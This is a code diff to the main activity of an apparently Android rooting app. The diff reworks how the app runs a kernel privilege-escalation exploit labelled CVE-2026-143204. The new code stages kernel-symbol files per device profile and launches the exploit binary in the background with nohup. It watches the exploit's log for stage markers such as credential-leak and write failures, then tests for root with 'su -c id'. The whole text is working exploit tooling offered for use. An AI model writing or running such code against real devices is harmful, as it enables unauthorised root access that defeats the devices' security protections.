@@ -9586,21 +9586,55 @@ public class MainActivity extends Activity {
                                 return;
                             }
                             String mgr143204 = chosen != null ? chosen.pkg : "";
+                            String ksyms143204 = "ksyms_raw-aap-6.12.81.txt";
+                            if ("profile-g142-6.12.58.json".equals(prof143204)) {
+                                ksyms143204 = "ksyms_raw-g142-6.12.58.txt";
+                            }
+                            String cpKsyms = Shell.exec("cp /data/local/tmp/cve143204/"
+                                    + ksyms143204 + " /data/local/tmp/ksyms_raw.txt 2>&1");
+                            if (cpKsyms.contains("Permission denied")
+                                    || cpKsyms.contains("__ERR__")) {
+                                append(cpKsyms);
+                                setStatus("状态：143204 准备 ksyms 失败", "#D88F8F");
+                                handled = true;
+                                return;
+                            }
                             append("[*] 执行 CVE-2026-143204（实验，profile="
                                     + prof143204 + "，manager=" + mgr143204
-                                    + "，最多运行 300 秒）…\n");
+                                    + "；后台运行并监视日志）…\n");
                             ui.post(new Runnable() {
                                 public void run() { showExecDialog(); }
                             });
                             attempted = true;
                             String env143204 = (mgr143204 != null && !mgr143204.isEmpty())
                                     ? "UAR_MANAGER=" + mgr143204 + " " : "";
-                            String cmd143204 = env143204
-                                    + "timeout 300 /data/local/tmp/cve143204/uar"
-                                    + " --profile /data/local/tmp/cve143204/" + prof143204
-                                    + " 2>&1";
-                            String out143204 = Shell.exec(cmd143204, 360000L);
+                            Shell.exec("cd /data/local/tmp/cve143204 && rm -f run.log"
+                                    + " && (nohup " + env143204 + "./uar --profile ./"
+                                    + prof143204 + " < /dev/null > run.log 2>&1 &)");
+                            String out143204 = "";
+                            boolean done143204 = false;
+                            long t143204 = SystemClock.elapsedRealtime();
+                            while (SystemClock.elapsedRealtime() - t143204 < 420000L) {
+                                try { Thread.sleep(1500L); } catch (Throwable ignored) {}
+                                out143204 = Shell.exec(
+                                        "cat /data/local/tmp/cve143204/run.log 2>/dev/null");
+                                if (out143204 == null) out143204 = "";
+                                if (out143204.contains("LATE_LOAD_END live=")
+                                        || out143204.contains("VIEW_FAIL")
+                                        || out143204.contains("GATE_FAIL")
+                                        || out143204.contains("WRITE_FAIL")
+                                        || out143204.contains("VERIFY_FAIL")
+                                        || out143204.contains("LEAK_FAIL")
+                                        || out143204.contains("CRED_LEAK_FAIL")
+                                        || out143204.contains("SELECT_FAIL")) {
+                                    done143204 = true;
+                                    break;
+                                }
+                            }
                             append(out143204);
+                            if (!done143204) {
+                                append("[-] 143204 等待超时（420 秒），日志如上；进程可能仍在运行或停在失败点\n");
+                            }
                             setExecStage(4);
                             String su143204 = Shell.exec("su -c id 2>&1");
                             append("[*] su 检测: " + firstLine(su143204) + "\n");
